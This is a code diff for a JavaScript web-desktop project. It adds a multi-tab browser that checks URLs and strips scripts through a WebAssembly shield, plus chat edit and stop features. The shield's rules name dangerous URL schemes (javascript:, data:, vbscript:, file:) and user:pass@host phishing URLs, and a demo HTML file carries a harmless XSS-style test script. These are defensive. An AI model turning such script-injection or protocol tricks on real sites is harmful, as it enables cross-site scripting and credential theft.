@@ -37,6 +37,7 @@
 
   // Everyday human-facing OS apps (Linux-style minimal core; games & extras are installed via Packages / AI)
   const NATIVE_APPS = [
+    { id: 'browser',  label: 'Browser',          icon: '🌐', w: 920, h: 610, desc: 'Fast Wasm-shielded web browser (zero-script reader + sandboxed live web)' },
     { id: 'files',    label: 'Files',            icon: '◫', w: 600, h: 420, desc: 'Manage workspace files & sync with your local PC' },
     { id: 'notes',    label: 'Notes',            icon: '▤', w: 540, h: 410, desc: 'Write notes & copy/paste with local clipboard' },
     { id: 'terminal', label: 'Terminal',         icon: '>_', w: 640, h: 410, desc: 'Rich OS shell (30+ commands, Tab complete, pipes, AI)' },
@@ -65,9 +66,17 @@
       '/home/Documents/Memo.md': [
         '# 作業メモ',
         '- [x] Music Player (♫) を流しながら作業する（右下で音量調整）',
+        '- [ ] Browser (🌐) で Wasm Shield ブラウジングを試す',
         '- [ ] AI Hub (✦) で利用可能な AI をスキャンして連携する',
         '- [ ] デスクトップ右クリックでテーマ切替やウィンドウ整列を試す',
-        '- [ ] PC のテキストファイルをドラッグ＆ドロップで取り込んでみる',
+      ].join('\n'),
+      '/home/Documents/demo.html': [
+        '<!doctype html><html><head><title>Local jot OS Page</title></head><body>',
+        '<h1>jot OS Local Web Preview</h1>',
+        '<p>This HTML file lives inside your SHA-256 verified <b>/home</b> VFS.</p>',
+        '<script>window.__xss = "blocked by jot_browser_shield.wasm";</script>',
+        '<ul><li>Zero-alloc O(N) Wasm sanitization</li><li>Runs 100% offline &amp; on GitHub Pages</li></ul>',
+        '</body></html>',
       ].join('\n'),
     };
   }
@@ -100,12 +109,27 @@
   let lastAiScan = { relayOk: false, latencyMs: 0, discovered: [] };
   let activeAiChoice = { provider: 'ollama', model: '', submodel: '', effort: '' };
   let aiCallInFlight = false;
+  let activeAiAbort = null;
+  let activeAiUserMsgId = 0;
   let aiActiveTab = 'chat'; // 'chat' | 'packages' | 'engines'
   let chatHistory = []; // { id, role: 'user'|'assistant'|'build', text, ts, typing?, label?, action? }
   let chatMsgSeq = 0;
   let installedPkgIds = new Set(['music', 'starfighter']); // Minimal base + Music & HD 3D Starfighter showcase; users install more via Packages / AI
   let recentlyInstalledId = '';
   let lastHwProbe = null;
+  let webShield = null;
+  let browserTabs = [];
+  let activeBrowserTabId = 0;
+  let browserTabSeq = 0;
+  let browserBookmarks = [
+    { title: 'Home', url: 'jot://home' },
+    { title: 'Wikipedia', url: 'https://ja.wikipedia.org/wiki/WebAssembly' },
+    { title: 'Hacker News', url: 'https://news.ycombinator.com' },
+    { title: 'GitHub jot', url: 'https://github.com/cetusk/jot' },
+    { title: 'OpenStreetMap', url: 'https://www.openstreetmap.org/export/embed.html?bbox=139.68%2C35.65%2C139.79%2C35.72&layer=mapnik', mode: 'live' },
+    { title: 'Local HTML', url: 'jot://vfs/home/Documents/demo.html' },
+    { title: 'Shield Lab', url: 'jot://shield' },
+  ];
 
   const AI_SUBMODELS = {
     'cli:claude': [
@@ -875,6 +899,7 @@
   }
 
   async function openApp(appId, opts = {}) {
+    if (appId === 'browser') return openBrowserWindow(opts.url || 'jot://home');
     if (appId === 'files') return openFilesWindow();
     if (appId === 'notes') return openNotesWindow(opts.path);
     if (appId === 'terminal') return openTerminalWindow();
@@ -1040,7 +1065,7 @@
   // ---- 3. Rich Interactive Terminal (30+ Commands, History, Tab Autocomplete, > Redir, | grep) -----------------
   const TERM_CMDS = [
     'help', 'ls', 'cd', 'pwd', 'cat', 'head', 'tail', 'grep', 'wc', 'cp', 'mv', 'mkdir', 'touch', 'rm',
-    'tree', 'find', 'echo', 'ps', 'top', 'kill', 'open', 'run', 'close', 'pkg', 'vol', 'theme', 'arrange',
+    'tree', 'find', 'echo', 'ps', 'top', 'kill', 'open', 'run', 'close', 'browser', 'pkg', 'vol', 'theme', 'arrange',
     'ai', 'devices', 'hw', 'local', 'ipc', 'vault', 'neofetch', 'uname', 'date', 'uptime', 'history', 'clear',
   ];
 
@@ -1151,8 +1176,13 @@
       closeSlot(sl);
       return 'stopped slot #' + sl;
     }
+    if (cmd === 'browser') {
+      const target = args.join(' ') || 'jot://home';
+      openBrowserWindow(target);
+      return 'opened jot Browser -> ' + target;
+    }
     if (cmd === 'open' || cmd === 'run') {
-      if (!args[0]) return 'usage: open <files|notes|terminal|ai|monitor|devices|music|breakout|synth|calc>';
+      if (!args[0]) return 'usage: open <browser|files|notes|terminal|ai|monitor|devices|music|starfighter|breakout|synth|calc>';
       await openApp(args[0]);
       return 'opened ' + args[0];
     }
@@ -1489,9 +1519,10 @@
     return cfg.effort ? (baseName + ' · ' + cfg.effort) : baseName;
   }
 
-  async function askAiChat(question, includeHistory = true) {
+  async function askAiChat(question, includeHistory = true, signal = undefined) {
     const bridge = window.jotAiBridge;
     const cfg = getActiveAiConfig();
+    if (signal) cfg.signal = signal;
     if (!bridge || !cfg.model) return 'No connected AI selected. Open the "⚙ AI Engines" tab to scan local AIs or enter a session API key.';
     aiCallInFlight = true;
     renderAiHub();
@@ -1508,6 +1539,7 @@
       const reply = await bridge.callAiProvider(cfg, msgs);
       return reply.trim();
     } catch (e) {
+      if (e && e.name === 'AbortError') throw e;
       return 'AI error: ' + e.message;
     } finally {
       aiCallInFlight = false;
@@ -1589,13 +1621,38 @@
     if (tab === 'chat') { renderChatFeed(); setTimeout(() => { const p = $('ai-win-prompt'); if (p) p.focus(); }, 10); }
   }
 
+  function rewindAndEditChatMsg(msgId) {
+    if (activeAiAbort) { try { activeAiAbort.abort(); } catch {} activeAiAbort = null; }
+    const idx = chatHistory.findIndex(x => x.id === msgId);
+    if (idx < 0) return;
+    const text = chatHistory[idx].text || '';
+    chatHistory = chatHistory.slice(0, idx);
+    renderChatFeed();
+    const inp = $('ai-win-prompt');
+    if (inp) { inp.value = text; inp.focus(); inp.setSelectionRange(text.length, text.length); }
+  }
+
   function fillChatMsgElement(wrap, m) {
     const roleCls = m.role === 'user' ? 'me' : m.role === 'build' ? 'build' : 'ai';
     wrap.classList.remove('me', 'ai', 'build');
     wrap.classList.add('chat-msg', roleCls);
-    let who = wrap.querySelector('.chat-who');
-    if (!who) { who = document.createElement('div'); who.className = 'chat-who'; wrap.appendChild(who); }
+    let head = wrap.querySelector('.chat-msg-head');
+    if (!head) {
+      head = document.createElement('div');
+      head.className = 'chat-msg-head';
+      wrap.appendChild(head);
+    }
+    let who = head.querySelector('.chat-who');
+    if (!who) { who = document.createElement('div'); who.className = 'chat-who'; head.appendChild(who); }
     who.textContent = m.role === 'user' ? 'You' : (m.label || 'AI Assistant');
+    if (m.role === 'user' && !head.querySelector('.chat-edit-btn')) {
+      const eb = document.createElement('button');
+      eb.type = 'button'; eb.className = 'chat-edit-btn';
+      eb.textContent = '✎ Edit';
+      eb.title = 'Edit and resend from this message';
+      eb.onclick = () => rewindAndEditChatMsg(m.id);
+      head.appendChild(eb);
+    }
     let body = wrap.querySelector('.chat-body');
     if (!body) { body = document.createElement('div'); body.className = 'chat-body'; wrap.appendChild(body); }
     if (m.typing) {
@@ -1771,6 +1828,7 @@
               '<button type="button" class="xs" data-build="Retro falling blocks puzzle game with arrow keys and score" data-label="落ち物パズルゲームを作って">落ち物パズルを作る</button>' +
             '</div>' +
             '<form id="ai-win-form" class="ai-composer">' +
+              '<div class="ai-resize-grip" id="ai-composer-grip" title="Drag to resize chat input"></div>' +
               '<div class="ai-composer-row">' +
                 '<textarea id="ai-win-prompt" rows="2" placeholder="話しかけるだけで会話・アプリ作成・パッケージ導入ができます（Enter で送信 / Shift+Enter で改行）…"></textarea>' +
                 '<button type="submit" class="primary ai-send-btn" id="ai-send-go" title="Send (Enter)"><svg viewBox="0 0 24 24" aria-hidden="true"><path d="M2.01 21 23 12 2.01 3 2 10l15 2-15 2z"/></svg><span>Send</span></button>' +
@@ -1815,18 +1873,61 @@
         refreshAiDiscovery();
         notify('Connected BYOK ' + p + ' (session only)', 'ok');
       };
+      const SEND_HTML = '<svg viewBox="0 0 24 24" aria-hidden="true"><path d="M2.01 21 23 12 2.01 3 2 10l15 2-15 2z"/></svg><span>Send</span>';
+      const STOP_HTML = '<svg viewBox="0 0 24 24" aria-hidden="true"><rect x="5" y="5" width="14" height="14" rx="2"/></svg><span>Stop</span>';
       const setSendBusy = busy => {
         const b = $('ai-send-go');
-        if (b) b.disabled = busy;
+        if (!b) return;
+        b.classList.toggle('stop-mode', busy);
+        b.title = busy ? 'Stop and edit message' : 'Send (Enter)';
+        b.innerHTML = busy ? STOP_HTML : SEND_HTML;
+      };
+
+      // Drag handle to resize chat composer height smoothly
+      const grip = win.bodyEl.querySelector('#ai-composer-grip');
+      if (grip) {
+        grip.onmousedown = ev => {
+          ev.preventDefault();
+          const ta = $('ai-win-prompt');
+          if (!ta) return;
+          const startY = ev.clientY, startH = ta.getBoundingClientRect().height;
+          const onMove = me => {
+            const nh = Math.max(46, Math.min(260, Math.round(startH + (startY - me.clientY))));
+            ta.style.height = nh + 'px';
+          };
+          const onUp = () => {
+            window.removeEventListener('mousemove', onMove);
+            window.removeEventListener('mouseup', onUp);
+          };
+          window.addEventListener('mousemove', onMove);
+          window.addEventListener('mouseup', onUp);
+        };
+      }
+
+      const stopActiveAiCall = () => {
+        if (!activeAiAbort) return;
+        try { activeAiAbort.abort(); } catch {}
+        activeAiAbort = null;
+        if (activeAiUserMsgId) {
+          rewindAndEditChatMsg(activeAiUserMsgId);
+          activeAiUserMsgId = 0;
+        }
+        notify('Stopped — edit your message and resend', '');
       };
 
       const runInChatBuild = async (specPrompt, userDisplayText = '') => {
         if (aiCallInFlight) return;
         const t0 = Date.now(), label = formatAiLabel();
+        const ctrl = new AbortController();
+        activeAiAbort = ctrl;
         aiCallInFlight = true;
         setSendBusy(true);
         renderAiHub();
-        if (userDisplayText) chatHistory.push({ id: ++chatMsgSeq, role: 'user', text: userDisplayText, ts: t0 });
+        if (userDisplayText) {
+          const um = { id: ++chatMsgSeq, role: 'user', text: userDisplayText, ts: t0 };
+          activeAiUserMsgId = um.id;
+          chatHistory.push(um);
+        }
         const historyLines = ['[0s] ▶ Starting verified app build via ' + label];
         let liveStatus = 'Round 1/5: Generating program with AI…';
         const buildMsg = { id: ++chatMsgSeq, role: 'build', label: 'Verified App Builder · ' + label, text: historyLines[0] + '\n[0s] ⏳ ' + liveStatus, ts: t0 };
@@ -1857,7 +1958,7 @@
               liveStatus = 'Mounting app window…';
             }
             updateBuildCard();
-          });
+          }, ctrl.signal);
           liveStatus = '';
           const sec = Math.floor((Date.now() - t0) / 1000);
           if (r.ok) {
@@ -1872,10 +1973,13 @@
           updateBuildCard();
         } catch (e) {
           liveStatus = '';
+          if (e && e.name === 'AbortError') return;
           historyLines.push('[' + Math.floor((Date.now() - t0) / 1000) + 's] ❌ Error: ' + e.message);
           updateBuildCard();
         } finally {
           clearInterval(iv);
+          if (activeAiAbort === ctrl) activeAiAbort = null;
+          activeAiUserMsgId = 0;
           aiCallInFlight = false;
           setSendBusy(false);
           renderAiHub();
@@ -1883,9 +1987,10 @@
       };
 
       const sendUnifiedMessage = async (overrideText = '') => {
+        if (aiCallInFlight) { stopActiveAiCall(); return; }
         const inp = $('ai-win-prompt');
         const q = (overrideText || (inp ? inp.value : '')).trim();
-        if (!q || aiCallInFlight) return;
+        if (!q) return;
         if (!overrideText && inp) inp.value = '';
 
         // 1. Direct build or catalog package install intent inside conversation
@@ -1910,7 +2015,11 @@
 
         // 2. Natural multi-turn AI chat (with optional AI-triggered [[BUILD_APP:]] / [[INSTALL_PKG:]])
         const t0 = Date.now(), label = formatAiLabel();
-        chatHistory.push({ id: ++chatMsgSeq, role: 'user', text: q, ts: t0 });
+        const ctrl = new AbortController();
+        activeAiAbort = ctrl;
+        const userMsg = { id: ++chatMsgSeq, role: 'user', text: q, ts: t0 };
+        activeAiUserMsgId = userMsg.id;
+        chatHistory.push(userMsg);
         const pendingMsg = { id: ++chatMsgSeq, role: 'assistant', label, typing: true, text: 'Thinking via ' + label + '… (0s)', ts: t0 };
         chatHistory.push(pendingMsg);
         setSendBusy(true);
@@ -1919,9 +2028,9 @@
           pendingMsg.text = 'Thinking via ' + label + '… (' + Math.floor((Date.now() - t0) / 1000) + 's)';
           updateChatMsgInPlace(pendingMsg);
         }, 1000);
-        let followBuild = '', followPkg = '';
+        let followBuild = '', followPkg = '', aborted = false;
         try {
-          const rawAns = await askAiChat(q, true);
+          const rawAns = await askAiChat(q, true, ctrl.signal);
           let cleanAns = rawAns;
           const bMatch = cleanAns.match(/\[\[BUILD_APP:\s*([^\]]+)\]\]/i);
           if (bMatch) { followBuild = bMatch[1].trim(); cleanAns = cleanAns.replace(bMatch[0], '').trim(); }
@@ -1930,10 +2039,20 @@
           pendingMsg.typing = false;
           pendingMsg.text = cleanAns || (followBuild ? 'わかりました！検証済みアプリとしてビルド＆インストールを開始します。' : (followPkg ? 'インストールを開始します。' : rawAns));
           updateChatMsgInPlace(pendingMsg);
+        } catch (e) {
+          if (e && e.name === 'AbortError') aborted = true;
+          else {
+            pendingMsg.typing = false;
+            pendingMsg.text = 'AI error: ' + e.message;
+            updateChatMsgInPlace(pendingMsg);
+          }
         } finally {
           clearInterval(iv);
+          if (activeAiAbort === ctrl) activeAiAbort = null;
+          activeAiUserMsgId = 0;
           setSendBusy(false);
         }
+        if (aborted) return;
         if (followPkg && WASM_BUILTIN.some(b => b.id === followPkg)) {
           await installPackage(followPkg, true);
           const b = WASM_BUILTIN.find(x => x.id === followPkg);
@@ -2264,6 +2383,610 @@
     }));
   }
 
+  // ---- 7. Fast & Safe Wasm-Shielded Multi-Tab jot Browser (Phase 4.16C · GitHub Pages Ready) -------------------
+  const SHIELD_MAGIC = 5354586449852009521n; // "JOTSHLD1"
+  const SHIELD_VERDICT_NAMES = ['SAFE_WEB', 'SAFE_JOT_INTERNAL', 'SAFE_LOCAL_VFS', 'BLOCKED_PROTOCOL', 'BLOCKED_CRED_PHISH'];
+
+  async function ensureWebShield() {
+    if (webShield) return webShield;
+    const bytes = await fetch('./jot_browser_shield.wasm').then(r => {
+      if (!r.ok) throw new Error('HTTP ' + r.status + ' loading jot_browser_shield.wasm');
+      return r.arrayBuffer();
+    });
+    const { instance } = await WebAssembly.instantiate(bytes, {});
+    const x = instance.exports;
+    const inAt = x['region.In'].value;
+    const outAt = x['region.Out'].value;
+    const stAt = x['region.Stats'].value;
+    const mem = new Uint8Array(x.memory.buffer);
+    const dv = new DataView(x.memory.buffer);
+    const call = (cmd, len) => BigInt.asUintN(64, x.jot_browser_shield(BigInt(cmd), BigInt(len), inAt, outAt, stAt));
+    const stat = k => Number(dv.getBigUint64(stAt + k * 8, true));
+    webShield = {
+      bytes: bytes.byteLength,
+      checkUrl(rawUrl) {
+        const b = enc.encode(String(rawUrl || '')).subarray(0, 4096);
+        mem.set(b, inAt);
+        const t0 = performance.now();
+        const v = Number(call(1, b.length));
+        const execUs = Math.max(1, Math.round((performance.now() - t0) * 1000));
+        const magicOk = dv.getBigUint64(stAt + 8 * 8, true) === SHIELD_MAGIC;
+        return {
+          verdict: v,
+          kind: SHIELD_VERDICT_NAMES[v] || 'UNKNOWN',
+          blocked: v === 3 || v === 4,
+          reason: v === 3 ? 'Dangerous protocol or control byte blocked (javascript:/data:/vbscript:/file:)'
+            : v === 4 ? 'Credential-phishing URL authority (user:pass@host) blocked' : '',
+          execUs, magicOk,
+        };
+      },
+      sanitizeHtml(rawHtml) {
+        const b = enc.encode(String(rawHtml || '')).subarray(0, 65535);
+        mem.set(b, inAt);
+        const t0 = performance.now();
+        const outLen = Number(call(2, b.length));
+        const cleanText = dec.decode(mem.subarray(outAt, outAt + Math.min(65535, outLen))).trim();
+        const bytesIn = stat(1), bytesOut = stat(2), scriptsStripped = stat(3), embedsStripped = stat(4), handlersStripped = stat(5), tagsSeen = stat(6);
+        const magicOk = dv.getBigUint64(stAt + 8 * 8, true) === SHIELD_MAGIC;
+        const titleLen = Number(call(3, b.length));
+        const title = titleLen > 0 ? dec.decode(mem.subarray(outAt, outAt + Math.min(255, titleLen))).trim() : '';
+        const execUs = Math.max(1, Math.round((performance.now() - t0) * 1000));
+        return { title, cleanText, bytesIn, bytesOut, scriptsStripped, embedsStripped, handlersStripped, tagsSeen, execUs, magicOk };
+      },
+    };
+    return webShield;
+  }
+
+  function normalizeBrowserInput(raw) {
+    const s = String(raw || '').trim();
+    if (!s) return { url: 'jot://home', isSearch: false, query: '' };
+    if (/^(jot:|vfs:|javascript:|data:|vbscript:|file:|https?:)/i.test(s) || s.startsWith('/home/')) {
+      return { url: s, isSearch: false, query: '' };
+    }
+    if (/^[a-z0-9-]+(\.[a-z0-9-]+)+(\/.*)?$/i.test(s) && !/\s/.test(s)) {
+      return { url: 'https://' + s, isSearch: false, query: '' };
+    }
+    return { url: 'jot://search?q=' + encodeURIComponent(s), isSearch: true, query: s };
+  }
+
+  function createBrowserTab(url = 'jot://home', mode = 'shield') {
+    const tab = {
+      id: ++browserTabSeq,
+      url,
+      mode,
+      title: url === 'jot://home' ? 'Start Page' : url,
+      icon: '🌐',
+      history: [],
+      histIdx: -1,
+      loading: false,
+      shieldStat: null,
+      content: null,
+    };
+    browserTabs.push(tab);
+    activeBrowserTabId = tab.id;
+    return tab;
+  }
+
+  function activeBrowserTab() {
+    return browserTabs.find(t => t.id === activeBrowserTabId) || browserTabs[0] || null;
+  }
+
+  async function navigateBrowserTab(tab, rawInput, pushHist = true, forceMode = '') {
+    if (!tab) return;
+    if (forceMode) tab.mode = forceMode;
+    const norm = normalizeBrowserInput(rawInput);
+    const url = norm.url;
+    tab.url = url;
+    if (pushHist) {
+      tab.history = tab.history.slice(0, tab.histIdx + 1);
+      tab.history.push(url);
+      tab.histIdx = tab.history.length - 1;
+    }
+    tab.loading = true;
+    renderBrowserChrome();
+
+    let shield = null;
+    try { shield = await ensureWebShield(); } catch (e) {
+      tab.loading = false;
+      tab.content = { kind: 'error', title: 'Web Shield unavailable', message: e.message };
+      renderBrowserWindow();
+      return;
+    }
+
+    const policy = shield.checkUrl(url);
+    if (policy.blocked) {
+      tab.loading = false;
+      tab.icon = '🛑';
+      tab.title = 'Blocked by Shield';
+      tab.shieldStat = { blocked: true, text: '🛑 BLOCKED · ' + policy.kind + ' · ' + policy.execUs + ' us' };
+      tab.content = { kind: 'blocked', url, policy };
+      renderBrowserWindow();
+      return;
+    }
+
+    if (url === 'jot://home') {
+      tab.loading = false;
+      tab.icon = '⌂';
+      tab.title = 'Start Page';
+      tab.shieldStat = { blocked: false, text: '🛡 Shield Active · ' + shield.bytes + ' B · ' + policy.execUs + ' us' };
+      tab.content = { kind: 'home' };
+      renderBrowserWindow();
+      return;
+    }
+    if (url === 'jot://shield') {
+      tab.loading = false;
+      tab.icon = '🛡';
+      tab.title = 'Wasm Shield Lab';
+      tab.shieldStat = { blocked: false, text: '🛡 JOT-WASM-CERT/1 · zero_alloc' };
+      tab.content = { kind: 'shield_lab' };
+      renderBrowserWindow();
+      return;
+    }
+    if (url.startsWith('jot://vfs/') || url.startsWith('/home/')) {
+      const vpath = url.startsWith('jot://vfs/') ? '/' + url.slice('jot://vfs/'.length).replace(/^\/+/, '') : url;
+      const raw = vfsRead(vpath);
+      tab.loading = false;
+      if (raw === null) {
+        tab.icon = '⚠';
+        tab.title = 'Not found';
+        tab.content = { kind: 'error', title: 'Local file not found', message: vpath };
+      } else if (/\.html?$/i.test(vpath)) {
+        const res = shield.sanitizeHtml(raw);
+        tab.icon = '📄';
+        tab.title = res.title || vpath.split('/').pop();
+        tab.shieldStat = { blocked: false, text: '🛡 ' + res.scriptsStripped + ' scripts stripped · ' + res.execUs + ' us' };
+        tab.content = { kind: tab.mode === 'live' ? 'local_live' : 'reader', url, vpath, rawHtml: raw, title: tab.title, text: res.cleanText, stats: res };
+      } else {
+        tab.icon = '▤';
+        tab.title = vpath.split('/').pop();
+        tab.shieldStat = { blocked: false, text: '🛡 Local VFS · ' + policy.execUs + ' us' };
+        tab.content = { kind: 'reader', url, vpath, title: tab.title, text: raw, stats: { bytesIn: raw.length, bytesOut: raw.length, scriptsStripped: 0, embedsStripped: 0, handlersStripped: 0, tagsSeen: 0, execUs: policy.execUs } };
+      }
+      renderBrowserWindow();
+      return;
+    }
+    if (url.startsWith('jot://search?q=')) {
+      const q = decodeURIComponent(url.slice('jot://search?q='.length));
+      tab.icon = '🔍';
+      tab.title = 'Search: ' + q;
+      const lang = /[\u3040-\u30ff\u4e00-\u9faf]/.test(q) ? 'ja' : 'en';
+      try {
+        const apiUrl = 'https://' + lang + '.wikipedia.org/w/api.php?action=opensearch&origin=*&limit=8&search=' + encodeURIComponent(q);
+        const r = await fetch(apiUrl);
+        const data = await r.json();
+        const titles = data[1] || [], descs = data[2] || [], links = data[3] || [];
+        const items = titles.map((t, i) => ({ title: t, desc: descs[i] || '', url: links[i] || '' })).filter(x => x.url);
+        tab.loading = false;
+        tab.shieldStat = { blocked: false, text: '🛡 Search (' + lang + ') · 0 scripts · ' + policy.execUs + ' us' };
+        tab.content = { kind: 'search', query: q, lang, items };
+      } catch (e) {
+        tab.loading = false;
+        tab.content = { kind: 'error', title: 'Search offline or blocked', message: e.message, fallbackUrl: 'https://duckduckgo.com/?q=' + encodeURIComponent(q) };
+      }
+      renderBrowserWindow();
+      return;
+    }
+
+    if (tab.mode === 'live') {
+      tab.loading = false;
+      tab.icon = '🌐';
+      try { tab.title = new URL(url).hostname; } catch { tab.title = url; }
+      tab.shieldStat = { blocked: false, text: '🌐 Sandboxed Iframe · URL verified (' + policy.execUs + ' us)' };
+      tab.content = { kind: 'live_iframe', url };
+      renderBrowserWindow();
+      return;
+    }
+
+    try {
+      const uObj = new URL(url);
+      if (uObj.hostname === 'news.ycombinator.com') {
+        const ids = await fetch('https://hacker-news.firebaseio.com/v0/topstories.json').then(r => r.json());
+        const top = (Array.isArray(ids) ? ids.slice(0, 14) : []);
+        const stories = await Promise.all(top.map(id => fetch('https://hacker-news.firebaseio.com/v0/item/' + id + '.json').then(r => r.json()).catch(() => null)));
+        const items = stories.filter(Boolean).map(s => ({
+          title: s.title || '(untitled)',
+          desc: (s.score || 0) + ' pts · by ' + (s.by || 'anon') + ' · ' + (s.descendants || 0) + ' comments',
+          url: s.url || ('https://news.ycombinator.com/item?id=' + s.id),
+        }));
+        tab.loading = false;
+        tab.icon = '📰';
+        tab.title = 'Hacker News';
+        tab.shieldStat = { blocked: false, text: '🛡 HN Live Feed · 0 scripts · ' + policy.execUs + ' us' };
+        tab.content = { kind: 'feed', heading: 'Hacker News — Top Stories', sourceUrl: url, items };
+        renderBrowserWindow();
+        return;
+      }
+      const wikiM = uObj.hostname.match(/^([a-z-]+)\.wikipedia\.org$/i);
+      if (wikiM && uObj.pathname.startsWith('/wiki/')) {
+        const lang = wikiM[1], slug = uObj.pathname.slice('/wiki/'.length);
+        const restUrl = 'https://' + lang + '.wikipedia.org/api/rest_v1/page/mobile-html/' + slug;
+        let html = '';
+        try {
+          const r = await fetch(restUrl);
+          if (r.ok) html = await r.text();
+        } catch {}
+        if (!html) {
+          const sum = await fetch('https://' + lang + '.wikipedia.org/api/rest_v1/page/summary/' + slug).then(r => r.json());
+          html = '<title>' + (sum.title || slug) + '</title><h1>' + (sum.title || slug) + '</h1><p>' + (sum.extract || '') + '</p>';
+        }
+        const res = shield.sanitizeHtml(html);
+        tab.loading = false;
+        tab.icon = '📖';
+        tab.title = res.title || decodeURIComponent(slug).replace(/_/g, ' ');
+        tab.shieldStat = { blocked: false, text: '🛡 ' + res.scriptsStripped + ' scr / ' + res.embedsStripped + ' emb stripped · ' + res.execUs + ' us' };
+        tab.content = { kind: 'reader', url, title: tab.title, text: res.cleanText, stats: res };
+        renderBrowserWindow();
+        return;
+      }
+      const ghM = uObj.hostname === 'github.com' && uObj.pathname.match(/^\/([^/]+)\/([^/]+)\/?$/);
+      if (ghM) {
+        const [, owner, repo] = ghM;
+        const [meta, rd] = await Promise.all([
+          fetch('https://api.github.com/repos/' + owner + '/' + repo).then(r => r.ok ? r.json() : null),
+          fetch('https://api.github.com/repos/' + owner + '/' + repo + '/readme', { headers: { Accept: 'application/vnd.github.raw+json' } }).then(r => r.ok ? r.text() : ''),
+        ]);
+        const head = meta
+          ? ('# ' + meta.full_name + '\n' + (meta.description || '') + '\n\n- ★ Stars: **' + (meta.stargazers_count || 0) + '** · Language: **' + (meta.language || 'n/a') + '** · Default branch: `' + (meta.default_branch || 'main') + '`\n\n---\n\n')
+          : '';
+        const text = (head + (rd || '(README unavailable)')).slice(0, 24000);
+        const res = shield.sanitizeHtml('<title>' + owner + '/' + repo + '</title>');
+        tab.loading = false;
+        tab.icon = '🐙';
+        tab.title = owner + '/' + repo;
+        tab.shieldStat = { blocked: false, text: '🛡 GitHub API · 0 scripts · ' + res.execUs + ' us' };
+        tab.content = { kind: 'reader', url, title: owner + '/' + repo, text, stats: { bytesIn: text.length, bytesOut: text.length, scriptsStripped: 0, embedsStripped: 0, handlersStripped: 0, tagsSeen: 0, execUs: res.execUs } };
+        renderBrowserWindow();
+        return;
+      }
+      const r = await fetch(url);
+      if (!r.ok) throw new Error('HTTP ' + r.status);
+      const rawHtml = await r.text();
+      const res = shield.sanitizeHtml(rawHtml);
+      tab.loading = false;
+      tab.icon = '🛡';
+      tab.title = res.title || uObj.hostname;
+      tab.shieldStat = { blocked: false, text: '🛡 ' + res.scriptsStripped + ' scr / ' + res.handlersStripped + ' hnd stripped · ' + res.execUs + ' us' };
+      tab.content = { kind: 'reader', url, title: tab.title, text: res.cleanText, stats: res };
+      renderBrowserWindow();
+    } catch (e) {
+      tab.loading = false;
+      tab.icon = '🌐';
+      tab.title = url;
+      tab.shieldStat = { blocked: false, text: '🛡 CORS restricted — use Live or ↗' };
+      tab.content = { kind: 'cors_fallback', url, reason: e.message };
+      renderBrowserWindow();
+    }
+  }
+
+  function renderBrowserChrome() {
+    const tabbar = $('br-tabbar');
+    const tab = activeBrowserTab();
+    if (tabbar) {
+      const nodes = browserTabs.map(t => {
+        const b = document.createElement('div');
+        b.className = 'br-tab' + (t.id === activeBrowserTabId ? ' on' : '');
+        const ic = document.createElement('span'); ic.textContent = t.loading ? '⏳' : t.icon;
+        const tt = document.createElement('span'); tt.className = 'br-tab-t'; tt.textContent = t.title;
+        const xb = document.createElement('button'); xb.type = 'button'; xb.className = 'br-tab-x'; xb.textContent = '×';
+        xb.title = 'Close tab';
+        xb.onclick = ev => {
+          ev.stopPropagation();
+          browserTabs = browserTabs.filter(x => x.id !== t.id);
+          if (!browserTabs.length) {
+            const nt = createBrowserTab('jot://home');
+            navigateBrowserTab(nt, 'jot://home', true);
+          } else if (activeBrowserTabId === t.id) {
+            activeBrowserTabId = browserTabs[browserTabs.length - 1].id;
+            renderBrowserWindow();
+          } else {
+            renderBrowserChrome();
+          }
+        };
+        b.onclick = () => { activeBrowserTabId = t.id; renderBrowserWindow(); };
+        b.append(ic, tt, xb);
+        return b;
+      });
+      const addB = document.createElement('button');
+      addB.type = 'button'; addB.className = 'br-tab-add'; addB.textContent = '+'; addB.title = 'New Tab';
+      addB.onclick = () => {
+        const nt = createBrowserTab('jot://home');
+        navigateBrowserTab(nt, 'jot://home', true);
+      };
+      tabbar.replaceChildren(...nodes, addB);
+    }
+    if (!tab) return;
+    if ($('br-url')) $('br-url').value = tab.url;
+    if ($('br-back')) $('br-back').disabled = tab.histIdx <= 0;
+    if ($('br-fwd')) $('br-fwd').disabled = tab.histIdx >= tab.history.length - 1;
+    if ($('br-mode-shield')) $('br-mode-shield').classList.toggle('on', tab.mode === 'shield');
+    if ($('br-mode-live')) $('br-mode-live').classList.toggle('on', tab.mode === 'live');
+    const bmBtn = $('br-bm-add');
+    if (bmBtn) bmBtn.classList.toggle('on', browserBookmarks.some(b => b.url === tab.url));
+    const pill = $('br-shield-pill');
+    if (pill) {
+      pill.textContent = (tab.shieldStat && tab.shieldStat.text) || '🛡 Wasm Shield Ready';
+      pill.classList.toggle('bad', !!(tab.shieldStat && tab.shieldStat.blocked));
+    }
+    const bmBar = $('br-bmarks');
+    if (bmBar) {
+      bmBar.replaceChildren(...browserBookmarks.map(bm => {
+        const b = document.createElement('button');
+        b.type = 'button'; b.className = 'br-bm';
+        b.textContent = bm.title;
+        b.title = bm.url;
+        b.onclick = () => navigateBrowserTab(activeBrowserTab(), bm.url, true, bm.mode || 'shield');
+        return b;
+      }));
+    }
+  }
+
+  function renderBrowserWindow() {
+    renderBrowserChrome();
+    const view = $('br-view');
+    const tab = activeBrowserTab();
+    if (!view || !tab) return;
+    const c = tab.content || { kind: 'home' };
+
+    if (c.kind === 'home') {
+      const page = document.createElement('div');
+      page.className = 'br-page';
+      const hero = document.createElement('div');
+      hero.className = 'br-hero';
+      hero.innerHTML =
+        '<div class="br-hero-title">🌐 jot Browser</div>' +
+        '<div class="br-hero-sub">Every URL and reader page is screened by a formally verified pure-Wasm shield (<code>jot_browser_shield.wasm</code> · 0 scripts · 0 alloc · O(N) WCET).</div>';
+      const sf = document.createElement('form');
+      sf.className = 'br-search-box';
+      sf.innerHTML = '<input type="text" placeholder="URL を入力、またはキーワード検索（日本語 / English）…"><button type="submit" class="primary xs">Go</button>';
+      sf.onsubmit = ev => { ev.preventDefault(); const v = sf.querySelector('input').value.trim(); if (v) navigateBrowserTab(tab, v, true); };
+      hero.appendChild(sf);
+      page.appendChild(hero);
+
+      const dials = [
+        ['📖 Wikipedia (WebAssembly)', 'Wasm Shield Reader Demo', 'https://ja.wikipedia.org/wiki/WebAssembly', 'shield'],
+        ['📰 Hacker News Live', 'Zero-Script Top Stories', 'https://news.ycombinator.com', 'shield'],
+        ['🐙 GitHub: cetusk/jot', 'Live Repo & README Viewer', 'https://github.com/cetusk/jot', 'shield'],
